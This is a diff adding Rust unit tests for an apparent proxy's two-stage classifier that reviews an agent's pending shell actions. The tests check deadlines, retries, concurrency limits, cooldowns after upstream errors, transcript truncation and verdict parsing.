-            UsageStats::new(16),
-        );
+        )
+        .mode(AutoModeReviewMode::PerAction)
+        .max_verdicts(4)
+        .deadline(Instant::now() + Duration::from_secs(5))
+        .usage(UsageStats::new(16)));
+        let capture = crate::tracing_capture::TracingCapture::install();
         let out = review.run().await;
+        let log = capture.take();
         assert_eq!(
             out,
             verdicts(vec![(
@@ -2825,22 +3742,35 @@ mod tests {
             )])
         );
         assert_eq!(provider.calls(), 2);
+        assert!(
+            log.contains(
+                "auto mode review: classifier output was unparsable; action will be unavailable"
+            ),
+            "expected the stage-2 unparsable WARN, got:\n{log}"
+        );
+        assert!(log.contains("stage=stage_2"), "{log}");
+        assert!(log.contains("action_id=a"), "{log}");
+        assert!(log.contains("output_bytes=13"), "{log}");
+        assert!(log.contains("parse_failed=1"), "{log}");
+        assert!(log.contains("unavailable=1"), "{log}");
     }
 
     #[tokio::test]
     async fn per_action_stage_two_dispatch_without_text_is_unavailable() {
         let provider = Arc::new(TextProvider::new(&[Some("<block>yes"), None]));
         let (router, model) = review_router(provider.clone());
-        let review = review_with(
+        let review = review_with(ReviewCase::new(
             router,
             &model,
             vec![pending("a", "ls")],
-            AutoModeReviewMode::PerAction,
-            4,
-            Instant::now() + Duration::from_secs(5),
-            UsageStats::new(16),
-        );
+        )
+        .mode(AutoModeReviewMode::PerAction)
+        .max_verdicts(4)
+        .deadline(Instant::now() + Duration::from_secs(5))
+        .usage(UsageStats::new(16)));
+        let capture = crate::tracing_capture::TracingCapture::install();
         let out = review.run().await;
+        let log = capture.take();
         assert_eq!(
             out,
             verdicts(vec![(
@@ -2851,6 +3781,205 @@ mod tests {
             )])
         );
         assert_eq!(provider.calls(), 2);
+        assert!(
+            log.contains(
+                "auto mode review: classifier call produced no verdict; action will be unavailable"
+            ),
+            "expected the stage-2 missing-call DEBUG, got:\n{log}"
+        );
+        assert!(log.contains("stage=stage_2"), "{log}");
+        assert!(log.contains("action_id=a"), "{log}");
+        assert!(log.contains("dispatch_failed=1"), "{log}");
+        assert!(log.contains("unavailable=1"), "{log}");
+    }
+
+    #[tokio::test]
+    async fn per_action_stage_one_yes_after_deadline_skips_stage_two() {
+        let provider = Arc::new(
+            TextProvider::new(&[Some("<block>yes")]).with_delay(Duration::from_millis(40)),
+        );
+        let (router, model) = review_router(provider.clone());
+        let review = review_with(ReviewCase::new(
+            router,
+            &model,
+            vec![pending("a", "ls")],
+        )
+        .mode(AutoModeReviewMode::PerAction)
+        .max_verdicts(4)
+        .deadline(Instant::now() + Duration::from_millis(5))
+        .usage(UsageStats::new(16)));
+        let capture = crate::tracing_capture::TracingCapture::install();
+        let out = review.run().await;
+        let log = capture.take();
+        assert_eq!(
+            out,
+            verdicts(vec![(
+                "a",
+                Verdict::Unavailable {
+                    reason: UNAVAILABLE_REASON
+                }
+            )])
+        );
+        assert_eq!(provider.calls(), 1, "stage 2 must not be dispatched");
+        assert!(
+            log.contains(
+                "auto mode review: review deadline expired after stage 1; skipping stage 2 and marking the action unavailable"
+            ),
+            "expected the deadline WARN, got:\n{log}"
+        );
+        assert!(log.contains("action_id=a"), "{log}");
+        assert!(log.contains("deadline_expired=1"), "{log}");
+        assert!(log.contains("dispatch_failed=0"), "{log}");
+        assert!(log.contains("unavailable=1"), "{log}");
+    }
+
+    /// The classifier request is proxy-authored, so it must not inherit
+    /// a reasoning posture it did not ask for. On the OpenAI dialect
+    /// there is no per-provider policy to inherit from, so the proxy
+    /// pins the cheapest portable effort itself.
+    #[tokio::test]
+    async fn classifier_request_pins_low_effort_on_the_openai_dialect() {
+        let provider = Arc::new(RecordingProvider::default());
+        let (router, model) = review_router(provider.clone());
+        let review = review_with(ReviewCase::new(
+            router,
+            &model,
+            vec![pending("a", "ls")],
+        ));
+        let out = review.run().await;
+        let requests = provider.requests();
+        assert_eq!(requests.len(), 1, "one classifier call");
+        let request = &requests[0];
+        assert_eq!(
+            request
+                .output_config
+                .as_ref()
+                .and_then(|oc| oc.effort.as_deref()),
+            Some(CLASSIFIER_EFFORT),
+            "the classifier must pin the cheapest effort"
+        );
+        assert!(
+            request.thinking.is_none(),
+            "the classifier never sends a thinking field"
+        );
+        assert_eq!(out, verdicts(vec![("a", Verdict::Allowed)]));
+    }
+
+    /// On the Anthropic dialect the provider's own `thinking_when_absent`
+    /// policy owns the posture — the proxy must not add a second knob
+    /// next to it (MiniMax rejects `thinking:{"type":"disabled"}`).
+    #[tokio::test]
+    async fn classifier_request_leaves_the_posture_to_the_anthropic_dialect_policy() {
+        let provider = Arc::new(RecordingProvider::default());
+        let (router, model) = review_router_anthropic(provider.clone());
+        let review = review_with(ReviewCase::new(
+            router,
+            &model,
+            vec![pending("a", "ls")],
+        ));
+        review.run().await;
+        let requests = provider.requests();
+        assert_eq!(requests.len(), 1, "one classifier call");
+        let request = &requests[0];
+        assert!(
+            request.output_config.is_none(),
+            "the provider policy owns the posture"
+        );
+        assert!(request.thinking.is_none());
+    }
+
+    /// An upstream that rejects the pinned effort must not cost the
+    /// review its verdict: the proxy strips the field it added and
+    /// retries once, the same fail-safe the provider applies to its own
+    /// injected parameters.
+    #[tokio::test]
+    async fn pinned_effort_is_stripped_and_the_call_retried_once() {
+        let provider = Arc::new(EffortRejectingProvider::default());
+        let (router, model) = review_router(provider.clone());
+        let review = review_with(ReviewCase::new(
+            router,
+            &model,
+            vec![pending("a", "ls")],
+        ));
+        let capture = crate::tracing_capture::TracingCapture::install();
+        let out = review.run().await;
+        let log = capture.take();
+        let requests = provider.requests();
+        assert_eq!(requests.len(), 2, "one rejected call, one retry");
+        assert!(
+            requests[0].output_config.is_some(),
+            "the first call carries the pinned effort"
+        );
+        assert!(
+            requests[1].output_config.is_none(),
+            "the retry carries no effort"
+        );
+        assert_eq!(out, verdicts(vec![("a", Verdict::Allowed)]));
+        assert!(
+            log.contains("upstream rejected the pinned effort"),
+            "expected the rollback DEBUG, got:\n{log}"
+        );
+    }
+
+    /// The three ways a review can run out of budget must be told apart
+    /// in the WARN: only the third one means the upstream was actually
+    /// called.
+    #[tokio::test]
+    async fn classifier_call_cut_by_the_budget_reports_the_call_as_the_reason() {
+        let provider = Arc::new(SlowProvider {
+            delay: Duration::from_millis(200),
+        });
+        let (router, model) = review_router(provider.clone());
+        let review = review_with(
+            ReviewCase::new(router, &model, vec![pending("a", "ls")])
+                .deadline(Instant::now() + Duration::from_millis(20)),
+        );
+        let capture = crate::tracing_capture::TracingCapture::install();
+        let out = review.run().await;
+        let log = capture.take();
+        assert_eq!(
+            out,
+            verdicts(vec![(
+                "a",
+                Verdict::Unavailable {
+                    reason: UNAVAILABLE_REASON
+                }
+            )])
+        );
+        assert!(
+            log.contains("skipped=judge:deadline_call"),
+            "expected the in-flight call skip, got:\n{log}"
+        );
+    }
+
+    #[tokio::test]
+    async fn classifier_call_that_never_started_reports_the_spent_budget() {
+        let provider = Arc::new(RecordingProvider::default());
+        let (router, model) = review_router(provider.clone());
+        let review = review_with(
+            ReviewCase::new(router, &model, vec![pending("a", "ls")])
+                .deadline(Instant::now() - Duration::from_millis(1)),
+        );
+        let capture = crate::tracing_capture::TracingCapture::install();
+        let out = review.run().await;
+        let log = capture.take();
+        assert_eq!(
+            out,
+            verdicts(vec![(
+                "a",
+                Verdict::Unavailable {
+                    reason: UNAVAILABLE_REASON
+                }
+            )])
+        );
+        assert!(
+            provider.requests().is_empty(),
+            "nothing may be dispatched once the budget is spent"
+        );
+        assert!(
+            log.contains("skipped=judge:deadline "),
+            "expected the pre-dispatch skip, got:\n{log}"
+        );
     }
 
     #[tokio::test]
@@ -2902,5 +4031,568 @@ mod tests {
         let review = clamped.start(vec![pending("a", "ls")]);
         let out = review.run().await;
         assert_eq!(out.len(), 1);
+    }
+
+    enum ScriptedReply {
+        Text(String),
+        Error(u16),
+    }
+
+    struct ActiveCall<'a> {
+        active: &'a AtomicU32,
+    }
+
+    impl Drop for ActiveCall<'_> {
+        fn drop(&mut self) {
+            self.active.fetch_sub(1, Ordering::SeqCst);
+        }
+    }
+
+    struct ScriptedClassifierProvider {
+        scripts: Mutex<HashMap<(String, u8), ScriptedReply>>,
+        gates: Mutex<HashMap<(String, u8), Arc<tokio::sync::Semaphore>>>,
+        started_tx: tokio::sync::mpsc::UnboundedSender<(String, u8)>,
+        transcripts: Mutex<HashMap<(String, u8), Vec<String>>>,
+        call_count: AtomicU32,
+        active: AtomicU32,
+        max_active: AtomicU32,
+    }
+
+    impl ScriptedClassifierProvider {
+        fn new() -> (Arc<Self>, tokio::sync::mpsc::UnboundedReceiver<(String, u8)>) {
+            let (started_tx, started_rx) = tokio::sync::mpsc::unbounded_channel();
+            let provider = Arc::new(Self {
+                scripts: Mutex::new(HashMap::new()),
+                gates: Mutex::new(HashMap::new()),
+                started_tx,
+                transcripts: Mutex::new(HashMap::new()),
+                call_count: AtomicU32::new(0),
+                active: AtomicU32::new(0),
+                max_active: AtomicU32::new(0),
+            });
+            (provider, started_rx)
+        }
+
+        fn script_text(&self, command: &str, stage: u8, text: &str) {
+            self.scripts.lock().unwrap().insert(
+                (command.to_string(), stage),
+                ScriptedReply::Text(text.to_string()),
+            );
+        }
+
+        fn script_error(&self, command: &str, stage: u8, status: u16) {
+            self.scripts
+                .lock()
+                .unwrap()
+                .insert((command.to_string(), stage), ScriptedReply::Error(status));
+        }
+
+        fn gate(&self, command: &str, stage: u8) {
+            self.gates.lock().unwrap().insert(
+                (command.to_string(), stage),
+                Arc::new(tokio::sync::Semaphore::new(0)),
+            );
+        }
+
+        fn release(&self, command: &str, stage: u8) {
+            let gate = self
+                .gates
+                .lock()
+                .unwrap()
+                .get(&(command.to_string(), stage))
+                .cloned()
+                .expect("call is gated");
+            gate.add_permits(1);
+        }
+
+        fn calls(&self) -> u32 {
+            self.call_count.load(Ordering::SeqCst)
+        }
+
+        fn max_active(&self) -> u32 {
+            self.max_active.load(Ordering::SeqCst)
+        }
+
+        fn transcripts(&self) -> HashMap<(String, u8), Vec<String>> {
+            self.transcripts.lock().unwrap().clone()
+        }
+    }
+
+    fn classifier_stage_key(req: &MessagesRequest) -> ((String, u8), Vec<String>) {
+        let text = user_text_of(req);
+        let body = text
+            .split_once("<transcript>\n")
+            .and_then(|(_, rest)| rest.split_once("\n</transcript>\n").map(|(body, _)| body))
+            .expect("classifier request carries a transcript block");
+        let lines = body.lines().map(str::to_string).collect::<Vec<_>>();
+        let command = lines
+            .last()
+            .and_then(|line| serde_json::from_str::<Value>(line).ok())
+            .and_then(|value| {
+                value
+                    .get("Bash")
+                    .and_then(Value::as_str)
+                    .map(str::to_string)
+            })
+            .expect("last transcript line is the current Bash action");
+        let stage = if req.stop_sequences.is_some() { 1 } else { 2 };
+        ((command, stage), lines)
+    }
+
+    #[async_trait]
+    impl Provider for ScriptedClassifierProvider {
+        fn name(&self) -> &str {
+            "judge"
+        }
+
+        fn configured_model_rewrite(&self) -> &HashMap<String, String> {
+            no_rewrite()
+        }
+
+        async fn complete(
+            &self,
+            req: &MessagesRequest,
+            _model_rewrite: &HashMap<String, String>,
+        ) -> crate::error::Result<ProviderOutput> {
+            self.call_count.fetch_add(1, Ordering::SeqCst);
+            let current = self.active.fetch_add(1, Ordering::SeqCst) + 1;
+            self.max_active.fetch_max(current, Ordering::SeqCst);
+            let _active = ActiveCall {
+                active: &self.active,
+            };
+            let (key, transcript) = classifier_stage_key(req);
+            self.transcripts
+                .lock()
+                .unwrap()
+                .insert(key.clone(), transcript);
+            let _ = self.started_tx.send(key.clone());
+            let gate = self.gates.lock().unwrap().get(&key).cloned();
+            if let Some(gate) = gate {
+                let _permit = gate.acquire().await.expect("gate stays open");
+            }
+            let reply = self
+                .scripts
+                .lock()
+                .unwrap()
+                .remove(&key)
+                .unwrap_or_else(|| panic!("unexpected classifier call {key:?}"));
+            match reply {
+                ScriptedReply::Text(text) => Ok(ProviderOutput::Json(json!({
+                    "id": "msg_judge",
+                    "type": "message",
+                    "role": "assistant",
+                    "content": [{"type": "text", "text": text}],
+                    "model": "judge-model",
+                    "stop_reason": "end_turn",
+                    "stop_sequence": null,
+                    "usage": {"input_tokens": 2, "output_tokens": 3}
+                }))),
+                ScriptedReply::Error(status) => Err(crate::error::ProxyError::Upstream {
+                    status,
+                    body: "scripted".to_string(),
+                }),
+            }
+        }
+
+        async fn stream(
+            &self,
+            _req: &MessagesRequest,
+            _model_rewrite: &HashMap<String, String>,
+        ) -> crate::error::Result<ProviderOutput> {
+            Ok(ProviderOutput::Stream(Box::new(futures_util::stream::empty())))
+        }
+    }
+
+    fn legacy_tail_lines(lines: &[String], max_bytes: usize) -> Vec<String> {
+        if lines.is_empty() {
+            return Vec::new();
+        }
+        if max_bytes == 0 {
+            return vec![String::new()];
+        }
+        let mut total = 0usize;
+        let mut start = lines.len();
+        while start > 0 {
+            let cost = lines[start - 1].len() + 1;
+            if total + cost > max_bytes {
+                break;
+            }
+            total += cost;
+            start -= 1;
+        }
+        if start == lines.len() {
+            let last = &lines[lines.len() - 1];
+            return vec![truncate_utf8_bytes(last, max_bytes).to_string()];
+        }
+        lines[start..].to_vec()
+    }
+
+    #[test]
+    fn tail_line_views_match_the_legacy_selector_across_budgets() {
+        let cases = vec![
+            vec![],
+            vec!["only".to_string()],
+            vec!["a".to_string(), "bb".to_string(), "ccc".to_string()],
+            vec!["".to_string(), "".to_string(), "x".to_string()],
+            vec!["x".to_string(), "éééé".to_string()],
+            vec![
+                "short".to_string(),
+                "y".repeat(40),
+                "z".repeat(12),
+            ],
+        ];
+        for lines in cases {
+            let full: usize = lines.iter().map(|line| line.len() + 1).sum();
+            for budget in 0..=full + 2 {
+                let expected = legacy_tail_lines(&lines, budget);
+                let views = tail_line_views(lines.iter().map(String::as_str), budget);
+                let rendered = views
+                    .iter()
+                    .map(|view| view.as_ref().to_string())
+                    .collect::<Vec<_>>();
+                assert_eq!(rendered, expected, "lines={lines:?} budget={budget}");
+                assert_eq!(tail_lines(&lines, budget), expected);
+                let truncated =
+                    !lines.is_empty() && budget < lines.last().map_or(0, |line| line.len() + 1);
+                let owned = views
+                    .iter()
+                    .filter(|view| matches!(view, Cow::Owned(_)))
+                    .count();
+                assert_eq!(owned, usize::from(truncated), "lines={lines:?} budget={budget}");
+            }
+        }
+    }
+
+    #[test]
+    fn action_transcript_plan_matches_legacy_context_cutoffs() {
+        let history = vec![
+            r#"{"user":"go"}"#.to_string(),
+            r#"{"assistant":"hi"}"#.to_string(),
+        ];
+        let actions = vec![
+            pending("a", "ls"),
+            PendingAction {
+                id: "a".to_string(),
+                name: "Read".to_string(),
+                input: json!({"file_path": "/tmp/x"}),
+                input_incomplete: false,
+            },
+            pending("b", "rm"),
+            pending("a", "rm"),
+            PendingAction {
+                id: "a".to_string(),
+                name: "Read".to_string(),
+                input: json!({"file_path": "/tmp/y"}),
+                input_incomplete: false,
+            },
+        ];
+        let plan = ActionTranscriptPlan::new(&actions);
+        assert_eq!(plan.cutoffs, vec![0, 1, 2, 0, 1]);
+        for history in [history, Vec::new()] {
+            for (index, action) in actions.iter().enumerate() {
+                let mut legacy = history.clone();
+                for candidate in &actions {
+                    if candidate.id == action.id && candidate.name == action.name {
+                        break;
+                    }
+                    legacy.push(render_action_line(&candidate.name, &candidate.input));
+                }
+                legacy.push(render_action_line(&action.name, &action.input));
+                let view = plan.view(&history, index);
+                let rendered = view.lines().map(str::to_string).collect::<Vec<_>>();
+                assert_eq!(rendered, legacy, "index={index}");
+                for budget in [0usize, 7, 24, 4096] {
+                    let actual = tail_line_views(view.lines(), budget)
+                        .into_iter()
+                        .map(Cow::into_owned)
+                        .collect::<Vec<_>>();
+                    assert_eq!(
+                        actual,
+                        legacy_tail_lines(&legacy, budget),
+                        "index={index} budget={budget}"
+                    );
+                }
+            }
+        }
+        assert!(ActionTranscriptPlan::new(&[]).cutoffs.is_empty());
+    }
+
+    #[tokio::test]
+    async fn per_action_concurrency_limit_bounds_in_flight_calls() {
+        let (provider, mut started) = ScriptedClassifierProvider::new();
+        for key in [("a", 1), ("b", 1), ("b", 2), ("c", 1), ("d", 1), ("d", 2)] {
+            provider.gate(key.0, key.1);
+        }
+        provider.script_text("a", 1, "<block>no");
+        provider.script_text("b", 1, "<block>yes");
+        provider.script_text("b", 2, "<block>yes</block><category>cat</category><reason>b</reason>");
+        provider.script_text("c", 1, "not a verdict");
+        provider.script_text("d", 1, "<block>yes");
+        provider.script_text("d", 2, "<block>yes</block><category>cat</category><reason>d</reason>");
+        let (router, model) = review_router(provider.clone());
+        let usage = UsageStats::new(16);
+        let actions = vec![
+            pending("a", "a"),
+            pending("b", "b"),
+            pending("c", "c"),
+            pending("d", "d"),
+        ];
+        let review = review_with(
+            ReviewCase::new(router, &model, actions)
+                .mode(AutoModeReviewMode::PerAction)
+                .usage(usage.clone()),
+        );
+        let handle = tokio::spawn(async move { review.run_per_action_with_limit(2).await });
+
+        let mut first_two = vec![started.recv().await.unwrap(), started.recv().await.unwrap()];
+        first_two.sort();
+        assert_eq!(
+            first_two,
+            vec![("a".to_string(), 1), ("b".to_string(), 1)]
+        );
+        assert!(started.try_recv().is_err(), "only two calls in flight");
+
+        provider.release("a", 1);
+        assert_eq!(started.recv().await.unwrap(), ("c".to_string(), 1));
+        assert!(started.try_recv().is_err(), "limit stays two");
+
+        provider.release("c", 1);
+        assert_eq!(started.recv().await.unwrap(), ("d".to_string(), 1));
+        assert!(started.try_recv().is_err(), "limit stays two");
+
+        provider.release("b", 1);
+        assert_eq!(started.recv().await.unwrap(), ("b".to_string(), 2));
+        provider.release("d", 1);
+        assert_eq!(started.recv().await.unwrap(), ("d".to_string(), 2));
+
+        provider.release("b", 2);
+        provider.release("d", 2);
+        let out = handle.await.unwrap();
+        let unavailable = Verdict::Unavailable {
+            reason: UNAVAILABLE_REASON,
+        };
+        assert_eq!(
+            out,
+            verdicts(vec![
+                ("a", Verdict::Allowed),
+                (
+                    "b",
+                    Verdict::Flagged {
+                        explanation: "cat: b".into()
+                    }
+                ),
+                ("c", unavailable),
+                (
+                    "d",
+                    Verdict::Flagged {
+                        explanation: "cat: d".into()
+                    }
+                ),
+            ])
+        );
+        assert_eq!(provider.max_active(), 2);
+        assert_eq!(provider.calls(), 6);
+        assert_eq!(usage.snapshot(None, None, None).len(), 6);
+    }
+
+    #[tokio::test]
+    async fn per_action_reverse_completion_preserves_original_order() {
+        let (provider, mut started) = ScriptedClassifierProvider::new();
+        for key in [("a", 1), ("b", 1), ("c", 1), ("d", 1), ("d", 2)] {
+            provider.gate(key.0, key.1);
+        }
+        provider.script_text("a", 1, "<block>yes");
+        provider.script_text("a", 2, "<block>yes</block><category>cat</category><reason>a</reason>");
+        provider.script_text("b", 1, "<block>no");
+        provider.script_text("c", 1, "not a verdict");
+        provider.script_text("d", 1, "<block>yes");
+        provider.script_text("d", 2, "<block>yes</block><category>cat</category><reason>d</reason>");
+        let (router, model) = review_router(provider.clone());
+        let actions = vec![
+            pending("a", "a"),
+            pending("b", "b"),
+            pending("c", "c"),
+            pending("d", "d"),
+        ];
+        let review = review_with(
+            ReviewCase::new(router, &model, actions)
+                .mode(AutoModeReviewMode::PerAction),
+        );
+        let handle = tokio::spawn(async move { review.run_per_action_with_limit(4).await });
+
+        let mut first_four = Vec::new();
+        for _ in 0..4 {
+            first_four.push(started.recv().await.unwrap());
+        }
+        first_four.sort();
+        assert_eq!(
+            first_four,
+            vec![
+                ("a".to_string(), 1),
+                ("b".to_string(), 1),
+                ("c".to_string(), 1),
+                ("d".to_string(), 1),
+            ]
+        );
+        assert_eq!(provider.max_active(), 4);
+        assert!(started.try_recv().is_err());
+
+        provider.release("d", 1);
+        assert_eq!(started.recv().await.unwrap(), ("d".to_string(), 2));
+        provider.release("d", 2);
+        provider.release("c", 1);
+        provider.release("b", 1);
+        provider.release("a", 1);
+
+        let out = handle.await.unwrap();
+        let unavailable = Verdict::Unavailable {
+            reason: UNAVAILABLE_REASON,
+        };
+        assert_eq!(
+            out,
+            verdicts(vec![
+                (
+                    "a",
+                    Verdict::Flagged {
+                        explanation: "cat: a".into()
+                    }
+                ),
+                ("b", Verdict::Allowed),
+                ("c", unavailable),
+                (
+                    "d",
+                    Verdict::Flagged {
+                        explanation: "cat: d".into()
+                    }
+                ),
+            ])
+        );
+        assert_eq!(provider.calls(), 6);
+    }
+
+    #[tokio::test(start_paused = true)]
+    async fn per_action_concurrency_shares_one_deadline_across_stages() {
+        let (provider, mut started) = ScriptedClassifierProvider::new();
+        provider.gate("a", 2);
+        provider.gate("b", 1);
+        provider.script_text("a", 1, "<block>yes");
+        let (router, model) = review_router(provider.clone());
+        let actions = vec![pending("a", "a"), pending("b", "b")];
+        let review = review_with(
+            ReviewCase::new(router, &model, actions)
+                .mode(AutoModeReviewMode::PerAction)
+                .deadline(Instant::now() + Duration::from_secs(60)),
+        );
+        let handle = tokio::spawn(async move { review.run_per_action_with_limit(2).await });
+
+        assert_eq!(started.recv().await.unwrap(), ("a".to_string(), 1));
+        assert_eq!(started.recv().await.unwrap(), ("a".to_string(), 2));
+        assert_eq!(started.recv().await.unwrap(), ("b".to_string(), 1));
+        tokio::time::advance(Duration::from_secs(61)).await;
+
+        let out = handle.await.unwrap();
+        let unavailable = Verdict::Unavailable {
+            reason: UNAVAILABLE_REASON,
+        };
+        assert_eq!(
+            out,
+            verdicts(vec![
+                ("a", unavailable.clone()),
+                ("b", unavailable),
+            ])
+        );
+        assert_eq!(provider.calls(), 3);
+    }
+
+    #[tokio::test]
+    async fn per_action_past_deadline_marks_all_unavailable_without_calls() {
+        let (provider, _started) = ScriptedClassifierProvider::new();
+        let (router, model) = review_router(provider.clone());
+        let actions = vec![pending("a", "a"), pending("b", "b")];
+        let review = review_with(
+            ReviewCase::new(router, &model, actions)
+                .mode(AutoModeReviewMode::PerAction)
+                .deadline(Instant::now() - Duration::from_secs(1)),
+        );
+        let out = review.run().await;
+        let unavailable = Verdict::Unavailable {
+            reason: UNAVAILABLE_REASON,
+        };
+        assert_eq!(
+            out,
+            verdicts(vec![
+                ("a", unavailable.clone()),
+                ("b", unavailable),
+            ])
+        );
+        assert_eq!(provider.calls(), 0);
+    }
+
+    #[tokio::test]
+    async fn per_action_concurrent_failures_follow_last_writer_cooldown_and_release_tickets() {
+        let (provider, mut started) = ScriptedClassifierProvider::new();
+        provider.gate("a", 1);
+        provider.gate("b", 1);
+        provider.script_error("a", 1, 429);
+        provider.script_error("b", 1, 503);
+        let rate_limit = crate::config::RateLimitConfig {
+            rpm: None,
+            tpm: None,
+            max_concurrency: Some(1),
+            max_wait_ms: Some(5_000),
+        };
+        let (router, model) =
+            review_router_with_rate_limit(provider.clone(), Some(rate_limit));
+        let actions = vec![pending("a", "a"), pending("b", "b")];
+        let review = review_with(
+            ReviewCase::new(router.clone(), &model, actions)
+                .mode(AutoModeReviewMode::PerAction),
+        );
+        let handle = tokio::spawn(async move { review.run_per_action_with_limit(2).await });
+
+        assert_eq!(started.recv().await.unwrap(), ("a".to_string(), 1));
+        assert!(
+            started.try_recv().is_err(),
+            "b waits for the single concurrency slot"
+        );
+        provider.release("a", 1);
+        assert_eq!(started.recv().await.unwrap(), ("b".to_string(), 1));
+
+        let active = router.cooldown().active().await;
+        assert_eq!(active.len(), 1, "active cooldowns: {active:?}");
+        assert_eq!(active[0].0, "judge");
+        assert_eq!(active[0].1, 429);
+        assert!(active[0].2 > Duration::from_secs(30));
+        assert!(active[0].2 <= Duration::from_secs(60));
+
+        provider.release("b", 1);
+        let out = handle.await.unwrap();
+        let unavailable = Verdict::Unavailable {
+            reason: UNAVAILABLE_REASON,
+        };
+        assert_eq!(
+            out,
+            verdicts(vec![
+                ("a", unavailable.clone()),
+                ("b", unavailable),
+            ])
+        );
+        assert_eq!(provider.calls(), 2);
+        let active = router.cooldown().active().await;
+        assert_eq!(active.len(), 1, "active cooldowns: {active:?}");
+        assert_eq!(active[0].0, "judge");
+        assert_eq!(active[0].1, 503, "the later shorter failure overwrote 429");
+        assert!(active[0].2 <= Duration::from_secs(5));
+        assert!(active[0].2 > Duration::from_secs(0));
+    }
+
+    #[test]
+    fn salvage_verdicts_object_skips_a_truncated_trailing_candidate() {
+        let with_valid_prefix =
+            r#"{"verdicts":{"t0":{"flagged":false}}} then {"verdicts":{"t1":{"flagged":true"#;
+        let parsed = parse_batch_verdicts(with_valid_prefix);
+        assert_eq!(parsed.len(), 1);
+        assert_eq!(parsed.get("t0"), Some(&Verdict::Allowed));
+        assert!(parse_batch_verdicts(r#"{"verdicts":{"t1":{"flagged":true"#).is_empty());
     }
 }
